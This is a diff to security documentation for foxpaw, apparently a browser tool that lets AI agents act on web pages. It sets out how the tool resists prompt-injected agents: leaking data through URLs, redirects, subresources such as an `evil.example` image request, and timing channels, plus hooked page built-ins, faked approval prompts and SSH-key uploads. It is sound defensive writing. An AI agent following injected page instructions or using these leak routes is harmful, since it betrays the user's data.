@@ -88,7 +88,7 @@ Programs that connect to the broker's `/session` endpoint get tab leases and pau
 
 ## Inside the browser: what the tool enforces
 
-Every call is classified as a read, a write, or irreversible, and each site gets `allow`, `ask`, or `deny` per class ([policy.md](policy.md)). The decision happens before anything reaches the page. These attacks are covered by tests in [`test/adversarial.test.ts`](../test/adversarial.test.ts) and by the benchmark tasks `injection-status`, `secret-wrong-origin`, and `redirect-denied` ([benchmarks.md](benchmarks.md)):
+Every call is classified as a read, a write, or irreversible, and each site gets `allow`, `ask`, or `deny` per class ([policy.md](policy.md)). The decision happens before anything reaches the page. These attacks are covered by tests in [`test/adversarial.test.ts`](../test/adversarial.test.ts) and by the benchmark tasks `injection-status`, `secret-wrong-origin`, `redirect-denied`, `open-redirect-exfil`, `hooked-page-reads`, and `closed-embedded-frame` ([benchmarks.md](benchmarks.md)):
 
 | Attack | What happens |
 | --- | --- |
@@ -99,13 +99,38 @@ Every call is classified as a read, a write, or irreversible, and each site gets
 | The agent uploads `~/.ssh/id_ed25519` to a form | `upload` is irreversible: it asks, because the page's script can send the file anywhere as soon as it has it. |
 | The agent opens `file:///…`, `about:logins`, `about:config`, `view-source:` | Opening local files or the browser's own pages is irreversible and asks. |
 | A deny rule for `bank.example` is dodged with `BANK.example`, `bank.example.`, a port, credentials in the URL, or `%2E` | Normalized; still the same site. Lookalikes (`bank.example.evil.test`, `evilbank.example`) are other sites. |
-| An allowed site redirects the tab to a site whose reads are denied | The navigation runs (it was judged on where it started and where it said it was going), but the result shows only the landing origin, never its title or text. Further actions there are refused. `tabs` lists read-denied tabs by origin, without title. |
+| A named site redirects, links, or scripts the tab to a site you didn't name, with what the agent read in the URL | Under a policy that doesn't allow writes everywhere (strict, closed), every page load in the agent's tabs is held until the destination's `write` rule agrees. Each redirect hop is judged on its own, and a denied one is stopped before the request leaves the browser. Without such a policy the load runs. |
+| An allowed site redirects the tab to a site whose reads are denied | The result shows only the landing origin, never its title or text. Further actions there are refused. `tabs` lists read-denied tabs by origin, without title. |
+| A page replaces `String.prototype.includes`, `querySelectorAll`, or `matches` to catch the text and selectors the agent passes to `wait_for`, `query`, or a click | foxpaw runs its own page scripts in a sandbox that sees the page's DOM but none of its JavaScript, so the page's replacements never run. Only the agent's own `evaluate` runs in the page. |
 | A button inside an ad iframe on your bank's page | Judged by the bank's rules and the iframe's site; the stricter wins. |
+| An ad iframe on a named site carries instructions for the agent | Under a closed policy, frames from sites the agent may not read are cut out of every read, and the result names them. |
 | A lookalike login page asks for your password | Secrets are filled only on the origins you list for them. The model only ever handles the secret's name. After a fill, the value is scrubbed from every result and `evaluate` is refused on that page ([secrets.md](secrets.md)). |
 | A page fakes Ctrl+Alt+P to pause or resume the agent | Only trusted key presses count. |
 | A page clicks Approve on the in-tab prompt, or the agent does | The overlay lives in a closed shadow root in a sandbox page scripts can't reach, ignores untrusted clicks and clicks in its first 600 ms, and the broker holds every client's input while it's open, so only a person at the keyboard and mouse can answer it. Desktop and host prompts are outside the browser entirely. |
 | Element text tries to fake lines in the approval prompt ("Site: https://bank.example") or reorder it with bidirectional characters | Page-supplied text is collapsed to one clipped line, and bidirectional control characters are removed. |
 | Nobody answers a prompt | Two minutes of silence is a no. |
+
+## What strict and closed stop
+
+A prompt-injected agent wants two things: to read your data, and to get it to the attacker. Strict ([policy.md](policy.md#the-strict-setup-in-one-step)) limits where the agent can act. Closed ([policy.md](policy.md#closed-nothing-you-didnt-name)) also limits what it can read, so a page you didn't name can't put instructions in front of it at all.
+
+| Route | Default | Strict | Closed |
+| --- | --- | --- | --- |
+| The agent opens or navigates to an unnamed site with data in the URL | goes through | refused | refused |
+| A page on a named site redirects, links, or scripts the tab to an unnamed site | goes through | stopped before the request | stopped before the request |
+| A page hooks built-ins to catch the agent's selectors and text | sandboxed | sandboxed | sandboxed |
+| A page on an unnamed site puts instructions in front of the agent | read | read | refused, frames too |
+| A named site's page loads an image, script, or iframe from anywhere, built from what the agent typed | goes through | goes through | goes through |
+| The agent writes the data where a named site shows it to someone else (a comment, an email) | goes through | goes through on `--allow` sites | goes through on `--allow` sites |
+| Timing: what the agent scrolls, hovers, or waits for, watched by a page's script | possible | possible | only on named sites |
+
+The last three rows are what's left, and you should know them before you trust either preset:
+
+- **Subresources.** foxpaw holds only the tab's own page loads. If the agent types something into a named site and that site turns it into a request (a live link preview, an image search, an autocomplete that fetches `<img src="https://evil.example/?d=…">`), the request goes out. foxpaw can't tell those requests from the ones a page needs to work. Name only sites you trust not to fetch what users type from places you don't know.
+- **Writes on named sites.** Writes you allowed are writes the agent can aim anywhere on that site. An injected agent can post what it read as a comment, or email it from your inbox. `--ask` makes you see each one.
+- **Timing.** An injected agent can encode a few bits in its choice of what to scroll to, hover over, or wait for, and a script on the page can watch. It's slow and noisy, but not zero. Under closed, only named sites' pages (and the third-party scripts they load) can watch.
+
+Closed doesn't stop injection through a named site, either: an email in your inbox is a named site's page carrying someone else's words. It stops pages you didn't name from steering the agent, and limits what a steered agent can reach.
 
 ## What policy doesn't stop
 
@@ -113,8 +138,8 @@ Be honest with yourself about these before you allow writes on a site that matte
 
 - **Classification is a net, not a proof.** A `<div>` that sends a payment from a script on an ordinary click looks like any other click. A confirmation dialog that says "Are you sure?" without a risky word is accepted as a write. On sites where any click matters, set `write: "ask"` or `deny`.
 - **`evaluate` is a write.** Agents use it constantly to read pages, so it doesn't ask by default. Where irreversible actions only ask (the default), page script can still do what a click could. Sites that need more care: `write: "ask"`.
-- **Anything the agent can read, it can send.** A prompt-injected agent can put what it read into a URL on any site it's allowed to navigate to. If that matters, deny writes by default and allow only the sites the task needs.
-- **A redirect is a request.** When an allowed page redirects to a denied one, the denied site still receives one GET with your cookies. foxpaw hides the result and blocks further actions there; it can't take back the request.
+- **Anything the agent can read, it can send.** A prompt-injected agent can put what it read into a URL on any site it's allowed to navigate to. If that matters, deny writes by default and allow only the sites the task needs (strict); see [What strict and closed stop](#what-strict-and-closed-stop) for what that still leaves.
+- **A redirect is a request.** Without a policy that restricts writes, page loads aren't held: when an allowed page redirects to a site whose reads are denied, that site still receives one GET with your cookies. foxpaw hides the result and blocks further actions there; it can't take back the request.
 - **Approval fatigue.** A prompt you approve without reading protects nothing. foxpaw keeps prompts rare on purpose (logins and page script don't ask) and shows the site, the target, and the form's destination.
 - **Dynamic mode hides automation from sites.** `foxpaw launch --dynamic` keeps `navigator.webdriver` false and turns off Firefox's own "Allow remote control?" prompt, relying on foxpaw's guards instead. Some sites' terms forbid automated access; that's between you and them.
 
